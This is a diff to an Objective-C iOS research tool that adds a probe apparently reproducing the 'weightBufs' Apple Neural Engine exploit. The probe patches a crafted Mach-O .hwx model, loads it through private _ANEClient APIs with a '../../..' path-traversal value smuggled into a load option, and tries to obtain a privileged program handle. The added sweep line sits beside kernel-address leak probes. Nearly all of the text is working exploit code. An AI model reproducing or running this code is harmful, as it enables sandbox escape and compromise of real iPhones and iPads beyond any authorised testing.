@@ -4551,6 +4551,166 @@ out:
 #undef sum_line
 }
 
+// ===== HWX direct load: weightBufs recipe =====
+// _ANEModel modelAtURL + _ANEClient loadModel with kANEFIsInMemoryModelTypeKey
+// options. Patches cpusubtype (from a system H11 .hwx), __const/__fvmlib_init0/
+// __INIT,__text section flags, LC_THREAD proc-op rand field, then writes a
+// 0x4000-byte initInfo into __TEXT,__const (zeroed for programHandle-only).
+static uint32_t hwx_probe_cpussubtype(void)
+{
+    uint32_t sub = 0;
+    @autoreleasepool {
+        NSBundle *b = [NSBundle bundleWithPath:
+            @"/System/Library/PrivateFrameworks/AppleNeuralEngine.framework"];
+        [b load];
+        Class c = NSClassFromString(@"_ANEDeviceInfo");
+        NSString *aneSub = nil;
+        @try { aneSub = [c aneSubType]; } @catch (...) {}
+        if (!aneSub.length) { log_line("hwxload: no aneSubType\n"); return 0; }
+        NSString *want = aneSub.uppercaseString;
+        NSString *dir = @"/System/Library/ImagingNetworks";
+        NSArray *files = [[NSFileManager defaultManager]
+            contentsOfDirectoryAtPath:dir error:nil];
+        for (NSString *f in files) {
+            if (![f.pathExtension isEqualToString:@"hwx"]) continue;
+            if (![f containsString:want]) continue;
+            NSString *p = [dir stringByAppendingPathComponent:f];
+            FILE *fp = fopen(p.fileSystemRepresentation, "rb");
+            if (!fp) continue;
+            unsigned char hdr[32];
+            if (fread(hdr, 1, 32, fp) == 32) {
+                uint32_t mg = *(uint32_t *)hdr;
+                uint32_t ct = *(uint32_t *)(hdr + 4);
+                uint32_t cs = *(uint32_t *)(hdr + 8);
+                log_line("hwxload: sys %s magic=%#x cpu=%#x sub=%#x\n",
+                         f.UTF8String, mg, ct, cs);
+                if (!sub) sub = cs;
+            }
+            fclose(fp);
+            if (sub) break;
+        }
+    }
+    return sub;
+}
+
+static void hwxload_probe(void)
+{
+#define sum_line(...) do { char _sb[512]; snprintf(_sb, sizeof(_sb), __VA_ARGS__); log_line("%s\n", _sb); } while(0)
+    log_line("[i] hwxload: weightBufs-recipe hwx load probe\n");
+    @autoreleasepool {
+        // 1. find correct cpusubtype from a system H11 .hwx
+        uint32_t subtype = hwx_probe_cpussubtype();
+        sum_line("hwxload: subtype=%#x", subtype);
+
+        // 2. locate our hwx in bundle resources
+        NSString *res = [[NSBundle mainBundle] resourcePath];
+        NSString *src = [res stringByAppendingPathComponent:@"ane_hwx.bin"];
+        if (![[NSFileManager defaultManager] fileExistsAtPath:src]) {
+            // fallback: Documents copy
+            NSString *docs = [NSHomeDirectory() stringByAppendingPathComponent:@"Documents/ane_hwx.bin"];
+            if ([[NSFileManager defaultManager] fileExistsAtPath:docs]) src = docs;
+        }
+        NSData *raw = [NSData dataWithContentsOfFile:src];
+        if (!raw || raw.length < 0x100) { sum_line("hwxload: no hwx data (%@)", src); return; }
+        sum_line("hwxload: src=%s len=%lu", src.UTF8String, (unsigned long)raw.length);
+
+        // 3. patch a mutable copy (weightBufs _hwx_patch_model)
+        size_t msz = raw.length + 0x10000;
+        uint8_t *mh = calloc(1, msz);
+        memcpy(mh, raw.bytes, raw.length);
+        struct mach_header *h = (struct mach_header *)mh;
+        if (h->magic != 0xfeedface && h->magic != 0xbeefface) {
+            sum_line("hwxload: bad magic %#x", h->magic); free(mh); return;
+        }
+        if (subtype) h->cpusubtype = subtype;
+        long initOff = -1;
+        struct load_command *lc = (struct load_command *)(mh + 1);
+        for (int i = 0; i < h->ncmds; i++,
+             lc = (struct load_command *)((char *)lc + lc->cmdsize)) {
+            if (lc->cmd == LC_SEGMENT_64) {
+                struct segment_command_64 *seg = (void *)lc;
+                struct section_64 *s = (void *)(seg + 1);
+                for (int j = 0; j < seg->nsects; j++, s++) {
+                    if (!strcmp(s->segname, "__TEXT") &&
+                        !strcmp(s->sectname, "__const")) {
+                        s->flags = 0x2C;
+                        initOff = (long)s->offset;
+                        sum_line("hwxload: __const off=%#lx size=%#llx",
+                                 initOff, s->size);
+                    }
+                    if (!strcmp(s->segname, "__FVMLIB") &&
+                        !strcmp(s->sectname, "__fvmlib_init0"))
+                        s->flags = 0;
+                    if (!strcmp(s->segname, "__INIT") &&
+                        !strcmp(s->sectname, "__text"))
+                        s->flags = 0x2a;
+                }
+            } else if (lc->cmd == LC_THREAD) {
+                // THREAD_PROCEDURE_OPERATION = 1; write rand at +0x830+0x10
+                struct { uint32_t flavor; } *t = (void *)lc;
+                if (t->flavor == 1)
+                    *(uint64_t *)((char *)lc + 0x830 + 0x10) = arc4random();
+            }
+        }
+        // 4. write zeroed initInfo into __const (programHandle-only attempt)
+        if (initOff > 0 && initOff + 0x4000 <= (long)msz)
+            memset(mh + initOff, 0, 0x4000);
+        size_t outsz = raw.length + 0x10000;
+
+        // 5. write model.hwx to tmp
+        NSString *mp = [NSTemporaryDirectory() stringByAppendingPathComponent:@"model.hwx"];
+        int fd = open(mp.fileSystemRepresentation, O_RDWR | O_CREAT | O_TRUNC, 0644);
+        if (fd < 0) { sum_line("hwxload: open fail %d", errno); free(mh); return; }
+        ssize_t wr = write(fd, mh, outsz);
+        close(fd);
+        free(mh);
+        sum_line("hwxload: wrote %s wr=%zd", mp.UTF8String, wr);
+
+        // 6. load via _ANEModel/_ANEClient (weightBufs recipe)
+        Class ANEModel = NSClassFromString(@"_ANEModel");
+        Class ANEClient = NSClassFromString(@"_ANEClient");
+        if (!ANEModel || !ANEClient) { sum_line("hwxload: classes missing"); return; }
+        id anec = [ANEClient sharedConnection];
+        if (!anec) { sum_line("hwxload: no sharedConnection"); return; }
+
+        char trav[0x2000];
+        snprintf(trav, sizeof trav,
+                 "../../../../../../../../../../../../../%s",
+                 NSTemporaryDirectory().fileSystemRepresentation);
+        NSString *model_str = NSTemporaryDirectory();
+        NSString *model_str2 = [NSString stringWithUTF8String:trav];
+
+        id md = ((id (*)(id,SEL,id,id))objc_msgSend)(
+            ANEModel, @selector(modelAtURL:key:),
+            [NSURL fileURLWithPath:mp], @"");
+        if (!md) { sum_line("hwxload: modelAtURL nil"); return; }
+        sum_line("hwxload: modelAtURL ok");
+
+        SEL lsel = @selector(loadModel:options:qos:error:);
+        NSError *err = nil;
+        NSMutableDictionary *opts = [@{ @"kANEFIsInMemoryModelTypeKey": model_str }
+                                     mutableCopy];
+        BOOL lok1 = ((BOOL(*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+            anec, lsel, md, opts, 2, &err);
+        sum_line("hwxload: load1 ok=%d err=%s", lok1, nserr_str(err));
+        [opts setValue:@YES forKey:@"kANEFInMemoryModelIsCachedKey"];
+        [opts setValue:model_str2 forKey:@"kANEFIsInMemoryModelTypeKey"];
+        err = nil;
+        BOOL lok2 = ((BOOL(*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+            anec, lsel, md, opts, 1, &err);
+        unsigned long long ph = 0;
+        @try { ph = ((unsigned long long (*)(id,SEL))objc_msgSend)(
+                  md, @selector(programHandle)); } @catch (...) {}
+        sum_line("hwxload: load2 ok=%d ph=%#llx err=%s", lok2, ph, nserr_str(err));
+        if (ph) {
+            log_line("[!!!] hwxload: PROGRAM HANDLE = %#llx\n", ph);
+            // keep md/anec reachable for later probes via globals? just log.
+        }
+    }
+out:
+#undef sum_line
+}
+
 // ===== E5RT probe: load system .hwx via Espresso C API =====
 // e5rt_program_library_create -> retain_program_function ->
 // program_function_load_for_execution => ANE programHandle (H11 direct path)
@@ -10602,6 +10762,7 @@ static void vmprot_probe(void)
         SWEEP_PHASE(ane_recon_probe);   // ANE/AVD user-client type census (open/close only)
         SWEEP_PHASE(ane_safe_probe);    // VALID ANE SendRequest only - in-bounds, no OOB
         SWEEP_PHASE(anehwx_probe);      // system .hwx direct load -> programHandle (no MIL)
+        SWEEP_PHASE(hwxload_probe);     // weightBufs-recipe patched-hwx load -> programHandle
         SWEEP_PHASE(e5rt_probe);        // Espresso e5rt API -> ANE program load
         SWEEP_PHASE(ioprop_leak_probe); // generic getProperty KVA sweep (read-only)
         SWEEP_PHASE(iohid_leak_probe);  // IOHID getProperty KVA leak (read-only, no panic)
